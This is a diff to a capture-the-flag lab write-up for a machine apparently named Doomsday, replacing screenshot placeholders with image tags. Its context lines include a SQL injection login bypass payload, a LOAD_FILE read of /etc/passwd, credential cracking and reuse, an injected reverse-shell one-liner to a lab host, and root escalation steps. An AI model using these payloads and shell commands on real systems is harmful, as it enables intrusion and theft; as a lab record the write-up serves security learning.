@@ -52,7 +52,7 @@ This assessment achieved a **complete compromise**: I chained **seven distinct v
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #00 — Victory / Flag page</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>flag.php</code> page (or terminal) showing <b>"Congrats on finishing Doomsday! ~c0rruptedb1t"</b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/00-victory.png</code></p>
+<img src="screenshots/00-victory.png" width="840" alt="00-victory.png">
 </div>
 
 ---
@@ -71,7 +71,7 @@ This assessment achieved a **complete compromise**: I chained **seven distinct v
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #01 — Network discovery</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the terminal showing <code>arp-scan</code>/<code>netdiscover</code> output or <code>ping -c2 192.168.56.105</code> — proving you reached the target IPs <code>.105</code> / <code>.107</code></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/01-network.png</code></p>
+<img src="screenshots/01-network.png" width="840" alt="01-network.png">
 </div>
 
 ---
@@ -103,7 +103,7 @@ nmap -sS -sV -p- -T4 192.168.56.105
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #02 — Nmap scan</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the full <code>nmap -sV</code> output showing the <b>three open ports: 21 (ftp), 80 (http), 20507 (Stheno portal)</b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/02-nmap.png</code></p>
+<img src="screenshots/02-nmap.png" width="840" alt="02-nmap.png">
 </div>
 
 ### 4.2 Web Content Discovery
@@ -115,7 +115,7 @@ Found `/flag/` (flag.html, flag.html.bak), `/resources/`, and the injectable `/l
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #03 — Directory brute-force</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>dirb</code> results listing the discovered paths <b><code>/flag/</code>, <code>/login/</code>, <code>/resources/</code></b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/03-dirb.png</code></p>
+<img src="screenshots/03-dirb.png" width="840" alt="03-dirb.png">
 </div>
 
 ---
@@ -132,7 +132,7 @@ Grants an **Administrator** session (`accountType = 1`).
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #04 — SQLi authentication bypass</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the login form with payload <code>admin' -- -</code> entered, <b>and the resulting "Administrator" panel</b> you land on</p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/04-sqli.png</code></p>
+<img src="screenshots/04-sqli.png" width="840" alt="04-sqli.png">
 </div>
 
 ### 5.2 SQL Injection — UNION Dump + Arbitrary File Read &nbsp;`[CWE-89 / CWE-73]`
@@ -145,7 +145,7 @@ Exposed system users **`stheno` (UID 1000)** and **`developer` (UID 1001)**, and
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #05 — UNION dump + LOAD_FILE</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>LOAD_FILE('/etc/passwd')</code> output showing system users, <b>and/or the leaked PHP source with the hard-coded DB password</b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/05-loadfile.png</code></p>
+<img src="screenshots/05-loadfile.png" width="840" alt="05-loadfile.png">
 </div>
 
 ### 5.3 Offline Cracking → POP3 Pivot &nbsp;`[CWE-916 / CWE-200]`
@@ -158,7 +158,7 @@ Reusing `robert:dexter` on POP3 (port 110) unlocked his mailbox: the **zip passw
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #06 — Hash crack + POP3 mailbox</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> <code>john</code> showing <b><code>robert:dexter</code></b>, and/or the POP3 mailbox contents revealing the <b>zip password + door code</b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/06-pop3.png</code></p>
+<img src="screenshots/06-pop3.png" width="840" alt="06-pop3.png">
 </div>
 
 ### 5.4 AES Archive Crack & Extraction
@@ -170,7 +170,7 @@ Reusing `robert:dexter` on POP3 (port 110) unlocked his mailbox: the **zip passw
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #07 — Extract the dev package</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>7z x SthenoDev.zip</code> extraction succeeding, showing the files <b><code>SthenoDevTool</code>, <code>Project Atlas.pdf</code>, <code>STHENODEV.mp4</code></b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/07-zip.png</code></p>
+<img src="screenshots/07-zip.png" width="840" alt="07-zip.png">
 </div>
 
 ---
@@ -192,7 +192,7 @@ A **fourth patch** fixed a VM-freezing busy-loop (`0x6b1f: jmp 0x6b1f`), replace
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #08 — radare2 patching</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> a radare2 disassembly view of one patch (before/after NOPs), <b>and/or the patched client reaching the "Stheno Software Dev Login" menu</b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/08-r2-patch.png</code></p>
+<img src="screenshots/08-r2-patch.png" width="840" alt="08-r2-patch.png">
 </div>
 
 ---
@@ -222,7 +222,7 @@ Result: Login Successful → Profile shows "1. Shell Access"
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #09 — The forged login</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the devTool showing account <code>pwn</code> created, then <b>"Login Successful" and the profile offering "1. Shell Access"</b> (proof the forge worked)</p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/09-forge.png</code></p>
+<img src="screenshots/09-forge.png" width="840" alt="09-forge.png">
 </div>
 
 ### 7.3 Escape to a Stable Shell
@@ -234,7 +234,7 @@ echo ok; bash -c 'bash -i >& /dev/tcp/192.168.56.103/4444 0>&1'
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #10 — Reverse shell as `developer`</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the <code>nc</code> listener receiving the connection and <code>id</code> showing <b><code>uid=1001(developer)</code></b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/10-revshell.png</code></p>
+<img src="screenshots/10-revshell.png" width="840" alt="10-revshell.png">
 </div>
 
 ---
@@ -256,7 +256,7 @@ A `setreuid(0,0)` helper yields `uid=0(root) gid=0(root)` — **full root.** �
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #11 — Privilege escalation to root</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> running <code>/tmp/rootbash -p</code> then the helper, ending with <code>id</code> showing <b><code>uid=0(root) gid=0(root)</code></b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/11-root.png</code></p>
+<img src="screenshots/11-root.png" width="840" alt="11-root.png">
 </div>
 
 ---
@@ -272,7 +272,7 @@ As root, the admin's files revealed the final-stage assets:
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #12 — Root loot</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> <code>cat /root/.bash_history</code> or <code>ls -la /root/Documents/</code> showing <b><code>software.key</code> and <code>Project Phoenix.pdf</code></b></p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/12-loot.png</code></p>
+<img src="screenshots/12-loot.png" width="840" alt="12-loot.png">
 </div>
 
 ---
@@ -302,7 +302,7 @@ Over-committed vCPUs had frozen the CI test (`rcu_sched` soft-lockups). **Reduci
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #13 — Firmware deploy (UPDATEFW)</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the control-interface output showing <code>UPDATEFW</code> accepted — <b>"MOVED CODE TO SANDBOX FOR TESTING"</b> / the test result — after the FTP upload succeeds</p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/13-updatefw.png</code></p>
+<img src="screenshots/13-updatefw.png" width="840" alt="13-updatefw.png">
 </div>
 
 ---
@@ -320,7 +320,7 @@ wget -qO- http://192.168.56.105/flag.php
 <div align="center" style="border:3px solid #e01010; background:#fff5f5; padding:14px; margin:16px 0;">
 <p style="color:#e01010; font-weight:bold; font-size:16px; margin:0;">📸 EVIDENCE #14 — THE FLAG</p>
 <p style="color:#e01010; margin:6px 0 0 0;">📷 <b>Capture:</b> the final <code>wget -qO- http://192.168.56.105/flag.php</code> (or browser) output — the <b>"Congrats on finishing Doomsday! ~c0rruptedb1t"</b> victory screen</p>
-<p style="color:#9a9a9a; font-style:italic; margin:6px 0 0 0;">⬇ save as <code>screenshots/14-flag.png</code></p>
+<img src="screenshots/14-flag.png" width="840" alt="14-flag.png">
 </div>
 
 ---
